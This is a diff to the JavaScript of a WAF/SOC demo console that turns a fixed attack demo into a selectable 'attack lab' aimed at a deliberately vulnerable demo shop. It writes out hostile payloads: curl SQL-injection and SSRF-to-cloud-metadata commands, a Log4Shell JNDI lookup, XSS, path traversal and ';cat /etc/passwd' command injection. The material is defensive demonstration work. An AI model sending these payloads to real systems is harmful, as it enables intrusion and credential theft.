@@ -1,11 +1,10 @@
 // Sentinel SOC console. Every number on every view is computed here from the
 // event list the edge streams over the WebSocket; nothing is hard-coded.
-import { STAGES, buildPlan, runPlan } from './attack.js';
+import { ATTACKS, PRESETS, buildPlan, runPlan } from './attacks.js';
+import { registerTools } from './tools.js';
 import { eventPackets, SERVER_V4, SERVER_V6 } from './packet.js';
 
 const S = { events: [], actions: [], alerts: [], brain: { incidents: [] }, run: null, engine: null, policy: null, me: null, sent: {}, edge: {}, runner: null, ws: null, sel: null };
-const PLAN = buildPlan();
-const PLANNED = PLAN.reduce((m, p) => (m[p.stage] = (m[p.stage] || 0) + 1, m), {});
 const $ = (s, el = document) => el.querySelector(s);
 const esc = s => String(s ?? '').replace(/[&<>"']/g, c => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]));
 const fmt = n => Number(n).toLocaleString('en-US');
@@ -16,12 +15,9 @@ const api = (p, body) => fetch(p, { method: body ? 'POST' : 'GET', headers: body
 
 // ---------- classification ----------
 export function stageOf(e) {
+  if (e.attack) return e.attack;
   if (e.role === 'user') return 'users';
-  if (e.role === 'external') return 'external';
-  if (/Nikto/.test(e.ua)) return 'recon';
-  if (/sqlmap/.test(e.ua)) return 'sqli';
-  if (/python-requests/.test(e.ua)) return 'stuffing';
-  return 'exploit';
+  return 'external';
 }
 
 function metrics(evs = S.events) {
@@ -30,8 +26,8 @@ function metrics(evs = S.events) {
     m[e.verdict]++;
     if (e.compromised) m.compromised++;
     const st = stageOf(e);
-    const g = m.stages[st] ??= { sent: 0, allowed: 0, blocked: 0, dropped: 0, challenged: 0, compromised: 0 };
-    g.sent++; g[e.verdict]++; if (e.compromised) g.compromised++;
+    const g = m.stages[st] ??= { sent: 0, allowed: 0, blocked: 0, dropped: 0, challenged: 0, compromised: 0, would_block: 0 };
+    g.sent++; g[e.verdict]++; if (e.compromised) g.compromised++; if (e.would_block) g.would_block++;
     m.srcs.add(e.src);
     if (e.role === 'user') { m.users++; if (e.verdict !== 'allowed') m.usersBlocked++; }
     else { m.attack++; m.attackSrcs.add(e.src); if (e.verdict === 'allowed') m.attackReached++; }
@@ -74,6 +70,7 @@ function onMsg(m) {
   if (m.t === 'brain') { S.brain = m.brain; chips(); soon(); }
   if (m.t === 'run') { S.run = m.run; chips(); soon(); }
   if (m.t === 'alert') { S.alerts.push(m.alert); notify(m.alert); soon(); }
+  if (m.t === 'case') { const i = (S.cases ||= []).findIndex(c => c.id === m.c.id); if (i >= 0) S.cases[i] = m.c; else S.cases.push(m.c); soon(); }
 }
 
 function chips() {
@@ -109,10 +106,11 @@ function notify(al) {
 
 // ---------- router ----------
 const VIEWS = {
-  live: ['Live attack demo', viewLive], incidents: ['Incidents', viewIncidents], brain: ['Response brain', viewBrain], alerts: ['SOC alerts', viewAlerts],
+  live: ['Attack lab', viewLive], incidents: ['Incidents', viewIncidents], brain: ['Response brain', viewBrain], alerts: ['SOC alerts', viewAlerts],
   analyser: ['Protocol analyser', viewAnalyser], hunt: ['Threat hunt', viewHunt], lab: ['Rule lab', viewLab], evidence: ['Evidence & export', viewEvidence],
   downloads: ['Downloads & plans', viewDownloads], about: ['How this demo works', viewAbout], report: ['Run report', viewReport],
 };
+registerTools(VIEWS, () => ({ S, $, esc, fmt, pct, t, rel, api, metrics, stageOf, evRow, kpis, trafficChart, legend, alertHTML, attackName, attackById, ATTACKS, soon }));
 let current = null;
 function route() { const h = location.hash.replace(/^#\//, '').split('/'); return { v: VIEWS[h[0]] ? h[0] : 'live', arg: decodeURIComponent(h[1] || '') }; }
 function render() {
@@ -172,7 +170,7 @@ function trafficChart(evs, acts, w = 900, h = 220) {
 const legend = `<div class="legend"><span><i style="background:${COLORS.allowed}"></i>allowed</span><span><i style="background:${COLORS.blocked}"></i>blocked inline</span><span><i style="background:${COLORS.dropped}"></i>dropped by brain block</span><span><i style="background:${COLORS.challenged}"></i>challenged by brain</span><span><i style="background:none;border:1px dashed #f43f5e"></i>brain action</span></div>`;
 
 function evRow(e) {
-  return `<tr data-seq="${e.seq}"><td class="mono faint">${rel(e.ts)}</td><td class="mono">${esc(e.src)}</td><td><span class="pill ${e.role === 'user' ? 'ok' : e.role === 'external' ? 'info' : 'mute'}">${esc(e.role === 'user' ? 'user' : e.role === 'external' ? 'you' : stageOf(e))}</span></td><td class="mono trunc" title="${esc(e.method + ' ' + e.path)}">${esc(e.method)} ${esc(e.path)}</td><td class="mono">${e.status}</td><td class="v-${e.verdict}">${e.verdict}${e.compromised ? ' <span class="pill bad">compromised</span>' : ''}</td><td class="mono faint">${esc((e.rules || []).slice(0, 3).join(' '))}</td></tr>`;
+  return `<tr data-seq="${e.seq}"><td class="mono faint">${rel(e.ts)}</td><td class="mono">${esc(e.src)}</td><td><span class="pill ${e.role === 'user' ? 'ok' : e.role === 'external' ? 'info' : 'mute'}">${esc(attackName(stageOf(e)))}</span></td><td class="mono trunc" title="${esc(e.method + ' ' + e.path)}">${esc(e.method)} ${esc(e.path)}</td><td class="mono">${e.status}</td><td class="v-${e.verdict}">${e.verdict}${e.compromised ? ' <span class="pill bad">compromised</span>' : ''}</td><td class="mono faint">${esc((e.rules || []).slice(0, 3).join(' '))}</td></tr>`;
 }
 
 function alertHTML(al, withApprove) {
@@ -191,33 +189,63 @@ document.addEventListener('click', async e => {
 });
 
 // ---------- views ----------
+// ---------- attack lab (live view) ----------
+const SEL_KEY = 'sentinel.lab.sel';
+function loadSel() { try { const v = JSON.parse(localStorage.getItem(SEL_KEY)); if (Array.isArray(v)) return v; } catch { /* storage blocked */ } return PRESETS[0].attacks.slice(); }
+function saveSel(v) { try { localStorage.setItem(SEL_KEY, JSON.stringify(v)); } catch { /* storage blocked */ } }
+const LAB = { sel: loadSel(), mode: 'protect', term: [] };
+const attackById = id => ATTACKS.find(a => a.id === id);
+const attackName = id => id === 'users' ? 'Real users' : id === 'external' ? 'You (curl)' : (attackById(id) || { name: id }).name;
+
+function attackStatus(g, running) {
+  if (!g || !g.sent) return running ? '<span class="pill mute">queued</span>' : '';
+  if (g.compromised) return `<span class="pill bad">BREACHED ×${g.compromised}</span>`;
+  if (g.would_block && !g.compromised) return '<span class="pill warn">would block</span>';
+  const stopped = g.blocked + g.dropped + g.challenged;
+  if (stopped && g.allowed === 0) return '<span class="pill ok">STOPPED</span>';
+  if (stopped) return `<span class="pill ok">STOPPED</span> <span class="pill mute">${g.allowed} reached app, none succeeded</span>`;
+  return running ? '<span class="pill info">in progress</span>' : '<span class="pill mute">no effect</span>';
+}
+
 function viewLive() {
   const v = $('#view');
+  const groups = [...new Set(ATTACKS.map(a => a.group))];
   v.innerHTML = `
   <div class="banner" style="background-image:url('/img/attack-code.jpg')">
     <div class="grow">
-      <h2>Run a real attack against the protected shop</h2>
-      <p>Four attack stages and eight real-user sessions are sent as live HTTP requests to <code>/shop</code>. The Sentinel engine inspects every request at the edge, the brain decides on its own, and the SOC head's phone (right) receives each alert as it happens.</p>
+      <h2>Attack lab: pick the attacks, choose the protection, launch</h2>
+      <p>Each attack is a set of real HTTP requests modelled on the named tool, sent to the NovaGear shop through Sentinel while eight real shoppers keep browsing. With protection <b>OFF</b> you see the shop get breached; with protection <b>ON</b> you see the engine and the brain stop it.</p>
     </div>
-    <div style="display:flex;flex-direction:column;gap:8px;align-items:flex-end">
-      <button class="btn primary" id="launch" style="padding:13px 20px">Launch attack</button>
+    <div style="display:flex;flex-direction:column;gap:8px;align-items:flex-end;min-width:240px">
+      <div class="tabs" id="mode"><button data-m="protect" class="on">Protection ON</button><button data-m="monitor">Protection OFF</button></div>
+      <button class="btn primary" id="launch" style="padding:13px 20px">Launch selected attacks</button>
       <button class="btn small" id="notif">Enable desktop alerts</button>
     </div>
   </div>
-  <div class="stages" style="margin-top:16px" id="stages"></div>
+  <div class="panel" style="margin-top:16px"><header><h3>Attack catalogue</h3><span class="hint" id="selcount"></span><div class="grow"></div>
+    ${PRESETS.map(p => `<button class="btn small" data-preset="${p.id}">${esc(p.name)}</button>`).join('')}<button class="btn small" data-preset="all">All</button><button class="btn small" data-preset="none">None</button></header>
+    <div class="pad">${groups.map(g => `<div class="faint" style="font-size:11px;letter-spacing:1.2px;text-transform:uppercase;margin:6px 0 8px">${esc(g)}</div>
+      <div class="grid" style="grid-template-columns:repeat(auto-fill,minmax(280px,1fr));margin-bottom:12px">${ATTACKS.filter(a => a.group === g).map(a => `
+        <label class="stage acard" data-id="${a.id}" style="cursor:pointer;display:block">
+          <div style="display:flex;gap:8px;align-items:flex-start"><input type="checkbox" data-pick="${a.id}" style="margin-top:3px"><div style="flex:1"><h4 style="margin:0">${esc(a.name)}</h4><div class="faint" style="font-size:12px">${esc(a.tool)} · <span class="mono">${esc(a.target)}</span></div></div></div>
+          <div style="display:flex;gap:4px;flex-wrap:wrap;margin:8px 0"><span class="pill mute">${esc(a.owasp)}</span><span class="pill info">ATT&amp;CK ${esc(a.attack)}</span>${a.oat ? `<span class="pill warn">${esc(a.oat)}</span>` : ''}<span class="pill mute">${a.gen().length} req</span></div>
+          <p style="min-height:0;margin:0 0 6px">${esc(a.desc)}</p>
+          <div class="faint" style="font-size:12px"><b style="color:var(--muted)">Expected:</b> ${esc(a.expect)} <a href="${esc(a.ref)}" target="_blank" rel="noopener">payload source ↗</a></div>
+          <div class="res" data-res="${a.id}"></div>
+        </label>`).join('')}</div>`).join('')}</div></div>
   <div class="grid g6" style="margin-top:16px" id="kpis"></div>
   <div class="grid g31" style="margin-top:16px">
     <div class="grid" style="align-content:start">
+      <div class="panel"><header><h3>Attacker terminal</h3><div class="grow"></div><span class="hint">every attack request and what happened to it, newest last</span></header>
+        <pre id="term" class="mono" style="margin:0;height:300px;overflow:auto;padding:12px 14px;background:#04070c;border-radius:0 0 12px 12px;font-size:11.5px;line-height:1.55;white-space:pre-wrap;word-break:break-all"></pre></div>
+      <div class="panel"><header><h3>Results by attack</h3><div class="grow"></div><span class="hint" id="runinfo"></span></header><div class="scroll"><table class="t"><thead><tr><th>Attack</th><th class="n">Sent</th><th class="n">Blocked</th><th class="n">Dropped</th><th class="n">Challenged</th><th class="n">Reached app</th><th class="n">Breached</th><th>First stop</th><th>Outcome</th></tr></thead><tbody id="results"></tbody></table></div></div>
       <div class="panel"><header><h3>Requests per second, by verdict</h3><div class="grow"></div><span class="hint" id="chart-h"></span></header><div class="pad"><div id="chart"></div><div style="margin-top:8px">${legend}</div></div></div>
-      <div class="panel"><header><h3>Brain decisions</h3><div class="grow"></div><a href="#/brain" class="hint">open brain →</a></header><div class="scroll" style="max-height:260px"><table class="t"><thead><tr><th>t</th><th>Tier</th><th>Decision</th><th>Target</th><th>Confidence</th><th>Why</th></tr></thead><tbody id="acts"></tbody></table></div></div>
-      <div class="panel"><header><h3>Live request stream</h3><div class="grow"></div><span class="hint">newest first · click a row to open it in the analyser</span></header><div class="scroll" style="max-height:380px"><table class="t"><thead><tr><th>t</th><th>Source</th><th>Actor</th><th>Request</th><th>Status</th><th>Verdict</th><th>Rules</th></tr></thead><tbody id="stream"></tbody></table></div></div>
+      <div class="panel"><header><h3>Brain decisions</h3><div class="grow"></div><a href="#/brain" class="hint">open brain →</a></header><div class="scroll" style="max-height:280px"><table class="t"><thead><tr><th>t</th><th>Tier</th><th>Decision</th><th>Target</th><th>Confidence</th><th>Why</th></tr></thead><tbody id="acts"></tbody></table></div></div>
       <div class="panel"><header><h3>Attack it yourself</h3></header><div class="pad">
-        <p class="muted" style="margin-top:0">Requests you send use your real IP address and appear in the stream above as <span class="pill info">you</span>.</p>
+        <p class="muted" style="margin-top:0">Requests you send use your real IP address and appear in the terminal as <span class="pill info">You (curl)</span>. Repeated attacks get your IP blocked for an hour: that is the brain working.</p>
         <pre class="mono" style="margin:0;white-space:pre-wrap;color:#b6c3d3">curl -i "${location.origin}/shop/api/products?id=1%27%20OR%20%271%27=%271"
-curl -i "${location.origin}/shop/search?q=%3Cscript%3Ealert(1)%3C/script%3E"
-curl -i -A '\${jndi:ldap://x/a}' "${location.origin}/shop/"
-curl -i "${location.origin}/shop/api/products?id=3"      # normal request, allowed</pre>
-      </div></div>
+curl -i "${location.origin}/shop/api/stock?url=http://169.254.169.254/latest/meta-data/"
+curl -i "${location.origin}/shop/api/products?id=3"      # normal request, allowed</pre></div></div>
     </div>
     <div class="grid" style="align-content:start">
       <div class="phone"><div class="scr">
@@ -225,30 +253,67 @@ curl -i "${location.origin}/shop/api/products?id=3"      # normal request, allow
         <div class="ttl"><div class="av">S</div><div><b style="font-size:13px">Sentinel Alerts</b><div class="faint" style="font-size:11px">bot · P1–P3 escalations</div></div></div>
         <div class="msgs" id="msgs"></div>
       </div></div>
-      <div class="credit" style="text-align:center">The phone mirrors the alert feed. With a Telegram bot token configured, the same P1/P2 text is also delivered to Telegram.</div>
+      <div class="credit" style="text-align:center">Alerts arrive here the moment the brain decides. With a Telegram bot token configured, P1/P2 alerts also go to Telegram.</div>
+      <div class="panel"><header><h3>The shop being attacked</h3></header><div class="pad muted" style="font-size:12.5px">NovaGear is a separate Cloudflare Worker with <b>no public address</b>; Sentinel reaches it over a private service binding, the way a WAF sits in front of an origin. <a href="/shop/" target="_blank" rel="noopener">Browse it through Sentinel ↗</a></div></div>
     </div>
   </div>`;
+  const paintSel = () => {
+    for (const cb of v.querySelectorAll('[data-pick]')) cb.checked = LAB.sel.includes(cb.dataset.pick);
+    for (const c of v.querySelectorAll('.acard')) c.classList.toggle('live', LAB.sel.includes(c.dataset.id));
+    const n = PLAN_SIZE(LAB.sel);
+    $('#selcount').textContent = `${LAB.sel.length} selected · ${n} attack requests + real-user traffic`;
+  };
+  v.addEventListener('change', e => {
+    const cb = e.target.closest('[data-pick]');
+    if (!cb) return;
+    LAB.sel = cb.checked ? [...new Set([...LAB.sel, cb.dataset.pick])] : LAB.sel.filter(x => x !== cb.dataset.pick);
+    saveSel(LAB.sel); paintSel();
+  });
+  v.addEventListener('click', e => {
+    const p = e.target.closest('[data-preset]');
+    if (p) { LAB.sel = p.dataset.preset === 'all' ? ATTACKS.map(a => a.id) : p.dataset.preset === 'none' ? [] : PRESETS.find(x => x.id === p.dataset.preset).attacks.slice(); saveSel(LAB.sel); paintSel(); }
+    const m = e.target.closest('[data-m]');
+    if (m) { LAB.mode = m.dataset.m; for (const b of v.querySelectorAll('[data-m]')) b.classList.toggle('on', b.dataset.m === LAB.mode); }
+  });
   $('#launch').onclick = launch;
   $('#notif').onclick = async () => { if ('Notification' in window) { const p = await Notification.requestPermission(); $('#notif').textContent = p === 'granted' ? 'Desktop alerts on' : 'Desktop alerts blocked'; } beep('P2'); };
   if ('Notification' in window && Notification.permission === 'granted') $('#notif').textContent = 'Desktop alerts on';
-  $('#stream').onclick = e => { const tr = e.target.closest('tr'); if (tr) location.hash = '#/analyser/' + tr.dataset.seq; };
+  paintSel();
   let lastAlerts = -1, lastEv = -1;
   return {
     update() {
       const m = metrics();
+      const running = Boolean(S.runner) || (S.run && S.run.active);
       $('#kpis').innerHTML = kpis(m);
-      $('#stages').innerHTML = STAGES.map((st, i) => {
-        const g = m.stages[st.id] || { sent: 0, allowed: 0, blocked: 0, dropped: 0, challenged: 0, compromised: 0 };
-        const sentLocal = S.sent[st.id] || 0;
-        const prog = Math.min(1, Math.max(g.sent, sentLocal) / PLANNED[st.id]);
-        const live = S.runner && prog > 0 && prog < 1;
-        return `<div class="stage ${live ? 'live' : ''} ${prog >= 1 ? 'done' : ''}"><div class="n">Stage ${i + 1}</div><h4>${st.name}</h4><p>${st.desc}</p><div class="bar"><i style="width:${(prog * 100).toFixed(0)}%"></i></div>
-          <div class="res">${g.sent ? `<span class="pill mute">${g.sent} sent</span>` : ''}${g.blocked ? `<span class="pill bad">${g.blocked} blocked</span>` : ''}${g.dropped ? `<span class="pill bad">${g.dropped} dropped</span>` : ''}${g.challenged ? `<span class="pill warn">${g.challenged} challenged</span>` : ''}${g.allowed ? `<span class="pill ${g.compromised ? 'bad' : 'mute'}">${g.allowed} reached app</span>` : ''}${S.edge[st.id] ? `<span class="pill info" title="Cloudflare's managed rules answered 403 before the request reached Sentinel. Counted by this browser's attack runner; not in the event log.">${S.edge[st.id]} stopped by Cloudflare edge</span>` : ''}</div></div>`;
-      }).join('');
+      for (const el of v.querySelectorAll('[data-res]')) {
+        const g = m.stages[el.dataset.res];
+        el.innerHTML = g && g.sent ? `<div style="display:flex;gap:4px;flex-wrap:wrap;margin-top:8px">${attackStatus(g, running)}<span class="pill mute">${g.sent} sent</span>${g.blocked ? `<span class="pill bad">${g.blocked} blocked</span>` : ''}${g.dropped ? `<span class="pill bad">${g.dropped} dropped</span>` : ''}${g.challenged ? `<span class="pill warn">${g.challenged} challenged</span>` : ''}${S.edge[el.dataset.res] ? `<span class="pill info">${S.edge[el.dataset.res]} stopped by Cloudflare</span>` : ''}</div>` : '';
+      }
+      const ids = [...new Set([...(S.run && S.run.attacks || []), ...Object.keys(m.stages).filter(k => k !== 'users')]), 'users'];
+      $('#results').innerHTML = ids.filter(id => m.stages[id]).map(id => {
+        const g = m.stages[id];
+        const firstStop = S.events.find(e => (e.attack || stageOf(e)) === id && e.verdict !== 'allowed');
+        const act = S.actions.find(a => a.kind !== 'expired' && a.kind !== 'contained' && S.events.some(e => (e.attack || stageOf(e)) === id && (e.src === a.target || e.fp === a.target || ('account:' + (e.account || '')) === a.target)));
+        return `<tr><td><b>${esc(attackName(id))}</b></td><td class="n">${g.sent}</td><td class="n">${g.blocked}</td><td class="n">${g.dropped}</td><td class="n">${g.challenged}</td><td class="n">${g.allowed}</td><td class="n" style="${g.compromised ? 'color:#fb7185;font-weight:700' : ''}">${g.compromised}</td>
+          <td class="muted" style="font-size:12px">${firstStop ? `${rel(firstStop.ts)} ${firstStop.verdict}${(firstStop.rules || []).length ? ' by rule ' + firstStop.rules[0] : ''}` : '—'}${act ? `<br>brain: ${esc(act.kind)} @ ${rel(act.ts)}` : ''}</td>
+          <td>${id === 'users' ? (g.allowed === g.sent ? '<span class="pill ok">all allowed</span>' : `<span class="pill bad">${g.sent - g.allowed} blocked (false positives)</span>`) : attackStatus(g, running)}</td></tr>`;
+      }).join('') || '<tr><td colspan="9" class="empty">Select attacks above and launch.</td></tr>';
+      $('#runinfo').innerHTML = S.run ? `run ${esc(S.run.id)} · ${S.run.mode === 'monitor' ? '<span class="pill bad">protection OFF</span>' : '<span class="pill ok">protection ON</span>'}` : '';
+      if (S.events.length !== lastEv) {
+        lastEv = S.events.length;
+        const lines = S.events.filter(e => e.role !== 'user').slice(-220).map(e => {
+          const c = e.compromised ? '#fb7185' : e.verdict === 'allowed' ? (e.would_block ? '#fbbf24' : '#9ca3af') : e.verdict === 'challenged' ? '#fbbf24' : '#f472b6';
+          const tag = e.compromised ? `BREACHED: ${e.compromised}` : e.would_block ? `ALLOWED (would block: rule ${(e.rules || [])[0] || '?'})` : e.verdict === 'blocked' ? `BLOCKED rule ${(e.rules || []).join(',')}` : e.verdict === 'dropped' ? 'DROPPED (brain block)' : e.verdict === 'challenged' ? 'CHALLENGED (brain)' : `${e.status}`;
+          return `<span style="color:#56647a">${rel(e.ts).padStart(7)}</span> <span style="color:#7dd3fc">[${esc((e.attack || stageOf(e)).padEnd(10))} ${esc(e.src.padEnd(15))}]</span> ${esc(e.method)} ${esc(e.path.length > 90 ? e.path.slice(0, 90) + '…' : e.path)} <span style="color:${c}">→ ${esc(tag)}</span>`;
+        });
+        const term = $('#term');
+        const atEnd = term.scrollTop + term.clientHeight >= term.scrollHeight - 30;
+        term.innerHTML = lines.join('\n') || '<span style="color:#56647a">$ waiting for attack traffic…</span>';
+        if (atEnd) term.scrollTop = term.scrollHeight;
+      }
       $('#chart').innerHTML = trafficChart(S.events, S.actions);
-      $('#chart-h').textContent = S.run ? `run ${S.run.id} · started ${t(S.run.started)} UTC` : '';
+      $('#chart-h').textContent = S.run ? `started ${t(S.run.started)} UTC` : '';
       $('#acts').innerHTML = S.actions.filter(a => a.kind !== 'expired').slice().reverse().map(a => `<tr><td class="mono faint">${rel(a.ts)}</td><td><span class="pill ${a.tier.toLowerCase()}">${a.tier}</span></td><td><b>${esc(a.kind)}</b></td><td class="mono">${esc(a.target)}</td><td class="mono">${a.confidence ? a.confidence.toFixed(3) : '—'}</td><td class="muted">${esc(a.reason)}</td></tr>`).join('') || '<tr><td colspan="6" class="empty">No decisions yet.</td></tr>';
-      if (S.events.length !== lastEv) { lastEv = S.events.length; $('#stream').innerHTML = S.events.slice(-150).reverse().map(evRow).join(''); }
       if (S.alerts.length !== lastAlerts) {
         lastAlerts = S.alerts.length;
         const box = $('#msgs');
@@ -256,22 +321,26 @@ curl -i "${location.origin}/shop/api/products?id=3"      # normal request, allow
         box.scrollTop = box.scrollHeight;
       }
       $('#clock').textContent = new Date().toISOString().slice(11, 16) + ' UTC';
-      $('#launch').disabled = Boolean(S.runner);
-      $('#launch').textContent = S.runner ? 'Attack running…' : 'Launch attack';
+      $('#launch').disabled = Boolean(S.runner) || !LAB.sel.length;
+      $('#launch').textContent = S.runner ? 'Attack running…' : LAB.sel.length ? `Launch ${LAB.sel.length} attack${LAB.sel.length > 1 ? 's' : ''} · protection ${LAB.mode === 'monitor' ? 'OFF' : 'ON'}` : 'Select attacks to launch';
     },
   };
 }
 
+function PLAN_SIZE(ids) { return ATTACKS.filter(a => ids.includes(a.id)).reduce((n, a) => n + a.gen().length, 0); }
+
 async function launch() {
+  if (!LAB.sel.length) return;
+  if (LAB.mode === 'monitor' && !confirm('Protection OFF: attacks will reach the shop and succeed. Protection is restored automatically when the run ends. Continue?')) return;
   beep('P3');
-  const r = await api('/api/run/start', {});
+  const r = await api('/api/run/start', { mode: LAB.mode, attacks: LAB.sel });
   const j = await r.json();
   if (!r.ok) { alert(j.message || j.error); return; }
   S.sent = {}; S.edge = {};
   S.runner = new AbortController();
   soon();
   try {
-    await runPlan({ base: location.origin, token: j.token, plan: PLAN, signal: S.runner.signal, onResult: (item, status, verdict) => { S.sent[item.stage] = (S.sent[item.stage] || 0) + 1; if (status === 403 && !verdict) S.edge[item.stage] = (S.edge[item.stage] || 0) + 1; soon(); } });
+    await runPlan({ base: location.origin, token: j.token, plan: buildPlan(LAB.sel), signal: S.runner.signal, onResult: (item, status, verdict) => { S.sent[item.attack] = (S.sent[item.attack] || 0) + 1; if (status === 403 && !verdict) S.edge[item.attack] = (S.edge[item.attack] || 0) + 1; soon(); } });
   } finally {
     S.runner = null;
     api('/api/run/stop', {});
@@ -634,25 +703,19 @@ function viewDownloads() {
 }
 
 function viewAbout() {
-  $('#view').innerHTML = `<div class="panel pad" style="max-width:900px;line-height:1.65">
+  $('#view').innerHTML = `<div class="panel pad" style="max-width:920px;line-height:1.65">
   <h2 style="margin-top:0">What is real in this demo</h2>
-  <p><b>Real:</b> the detection engine is Sentinel's Go code compiled to WebAssembly and running in a Cloudflare Worker in front of the demo shop. Every request to <code>/shop</code>, from the attack runner or from your own <code>curl</code>, is inspected by it. The response brain is Sentinel's Go code too; its blocks and challenges change what happens to the next request. Every count is computed from the event log, which you can download.</p>
-  <p><b>Simulated, and why:</b> a browser has one IP address and cannot set a User-Agent, so the attack runner names the source address (only RFC 5737 / RFC 2544 test ranges) and the tool's user agent in headers the edge accepts only with this run's token. Ethernet/IP/TCP framing in the capture is reconstructed around the real HTTP bytes because the sensor sits at layer 7 behind Cloudflare. Telegram delivery is real once a bot token is configured; otherwise the phone panel mirrors the same alert text.</p>
-  <p><b>Two layers at the edge:</b> Cloudflare's own managed rules sit in front of the Worker and answer some famous payloads (Log4Shell, Shellshock) with 403 before Sentinel sees them. The attack runner counts those separately as <span class="pill info">stopped by Cloudflare edge</span>; they are not in Sentinel's event log. The Rule lab shows Sentinel's own verdict on the same payloads.</p>
-  <p><b>Not a claim:</b> numbers change slightly from run to run because timing is real. The shop is intentionally vulnerable so a missed attack would show up as <span class="pill bad">compromised</span>.</p>
-  <h3>Stages</h3><ol>${STAGES.map(s => `<li><b>${s.name}</b> — ${s.desc} (${PLANNED[s.id]} requests)</li>`).join('')}<li><b>Real users</b> — eight sessions browsing, searching and signing in (${PLANNED.users} requests)</li></ol>
-  <p class="credit">Background photos via Unsplash (Unsplash License), colour-graded for this console.</p></div>`;
+  <p><b>Real:</b> the detection engine is Sentinel's Go code compiled to WebAssembly, running in a Cloudflare Worker. The NovaGear shop is a <b>separate</b> Worker with no public address; Sentinel reaches it over a private service binding. Every request to <code>/shop</code>, from the attack lab or from your own <code>curl</code>, is inspected by the engine and judged by the brain (also Go), and the brain's blocks, challenges and account protections change what happens to the next request. Every count is computed from the event log, which you can download.</p>
+  <p><b>How we know an attack worked:</b> the shop is vulnerable on purpose. It never executes attacker input; each vulnerable handler recognises a payload that would have worked against the naive code it imitates and reports it in a response header. That is the ground truth behind <span class="pill bad">BREACHED</span>. Run an attack with protection <b>OFF</b> to see it.</p>
+  <p><b>Simulated, and why:</b> a browser has one IP address and cannot set a User-Agent, so the attack lab names the source address (only RFC 5737 / RFC 2544 test ranges) and the tool's user agent in headers the edge accepts only with this run's token. Packet framing below HTTP is reconstructed around the real HTTP bytes. Telegram delivery is real once a bot token is configured.</p>
+  <p><b>Two layers at the edge:</b> Cloudflare's managed rules sit in front of the Worker and answer some famous payloads (Log4Shell, Shellshock) before Sentinel sees them; the lab counts those separately.</p>
+  <p><b>Known gaps, shown openly:</b> there is no open-redirect signature yet, so that attack can succeed even with protection ON.</p>
+  <h3>The ${ATTACKS.length} attacks</h3><table class="t"><thead><tr><th>Attack</th><th>Tool</th><th>OWASP</th><th>ATT&amp;CK</th><th>Target</th></tr></thead><tbody>${ATTACKS.map(a => `<tr><td><b>${esc(a.name)}</b></td><td>${esc(a.tool)}</td><td>${esc(a.owasp)}</td><td class="mono">${esc(a.attack)}</td><td class="mono">${esc(a.target)}</td></tr>`).join('')}</tbody></table>
+  <p class="credit" style="margin-top:14px">Background photos via Unsplash (Unsplash License), colour-graded for this console.</p></div>`;
   return { update() {} };
 }
 
 // ----- printable run report (the PDF is this page, printed) -----
-const STAGE_INFO = {
-  recon: ['Nikto-style scanner probes /.env, /.git/config, /wp-admin/, /phpmyadmin/, /backup.zip …', 'Nikto/2.5.0'],
-  sqli: ["sqlmap payloads on /api/products?id= : 1' OR '1'='1 · UNION SELECT username,password FROM users · AND SLEEP(5) …", 'sqlmap/1.8.2'],
-  stuffing: ['POST /login with leaked email:password pairs from 32 addresses (28 in 198.51.100.0/24)', 'python-requests/2.31.0'],
-  exploit: ['Log4Shell ${jndi:…}, SSTI {{7*7}}, ../../etc/passwd, ;cat /etc/passwd, XSS, SSRF to 169.254.169.254', 'returns from 192.0.2.15'],
-  users: ['Eight sessions browsing, searching, viewing products and signing in (one typo)', 'Chrome, Firefox, Safari'],
-};
 function viewReport() {
   const v = $('#view');
   return {
@@ -663,29 +726,30 @@ function viewReport() {
       const dur = first && last ? ((last.ts - first.ts) / 1000).toFixed(0) : 0;
       const acts = S.actions.filter(a => a.kind !== 'expired');
       const blk = acts.find(a => a.kind === 'block-ip');
-      const rows = ['recon', 'sqli', 'stuffing', 'exploit', 'users'].map(id => {
-        const g = m.stages[id] || { sent: 0, allowed: 0, blocked: 0, dropped: 0, challenged: 0, compromised: 0 };
-        const name = id === 'users' ? 'Real users' : STAGES.find(x => x.id === id).name;
-        return `<tr><td><b>${name}</b><div class="faint" style="font-size:11.5px">${esc(STAGE_INFO[id][1])}</div></td><td style="font-size:12px">${esc(STAGE_INFO[id][0])}</td><td class="n">${g.sent}</td><td class="n">${g.blocked}</td><td class="n">${g.dropped}</td><td class="n">${g.challenged}</td><td class="n">${g.allowed}</td><td class="n">${g.compromised}</td></tr>`;
+      const order = [...ATTACKS.map(a => a.id).filter(id => m.stages[id]), ...Object.keys(m.stages).filter(id => !attackById(id) && id !== 'users'), 'users'].filter(id => m.stages[id]);
+      const rows = order.map(id => {
+        const g = m.stages[id];
+        const a = attackById(id);
+        return `<tr><td><b>${esc(attackName(id))}</b><div class="faint" style="font-size:11.5px">${esc(a ? a.tool + ' · ' + a.attack : id === 'users' ? 'Chrome, Firefox, Safari' : '')}</div></td><td style="font-size:12px">${esc(a ? a.desc : id === 'users' ? 'Eight sessions browsing, searching, reviewing and signing in' : 'Requests sent by hand')}</td><td class="n">${g.sent}</td><td class="n">${g.blocked}</td><td class="n">${g.dropped}</td><td class="n">${g.challenged}</td><td class="n">${g.allowed}</td><td class="n">${g.compromised}</td></tr>`;
       }).join('');
       const tl = [];
       for (const a of acts) tl.push([a.ts, `<span class="pill ${a.tier.toLowerCase()}">${a.tier}</span> <b>${esc(a.kind)}</b> <span class="mono">${esc(a.target)}</span>${a.confidence ? ` · confidence <b>${a.confidence.toFixed(3)}</b>` : ''} — ${esc(a.reason)}`]);
       for (const al of S.alerts) tl.push([al.ts + 0.5, `<span class="faint">alert delivered to SOC head:</span> ${esc(al.title)}`]);
-      for (const id of ['recon', 'sqli', 'stuffing', 'exploit']) {
+      for (const id of order.filter(x => x !== 'users')) {
         const e = S.events.find(x => stageOf(x) === id);
-        if (e) tl.push([e.ts - 0.5, `<b>${STAGES.find(x => x.id === id).name}</b> begins from <span class="mono">${esc(e.src)}</span>: <span class="mono">${esc(e.method + ' ' + e.path.slice(0, 70))}</span> → ${e.verdict}`]);
+        if (e) tl.push([e.ts - 0.5, `<b>${esc(attackName(id))}</b> begins from <span class="mono">${esc(e.src)}</span>: <span class="mono">${esc(e.method + ' ' + e.path.slice(0, 70))}</span> → ${e.verdict}`]);
       }
       tl.sort((a, b) => a[0] - b[0]);
       v.innerHTML = `
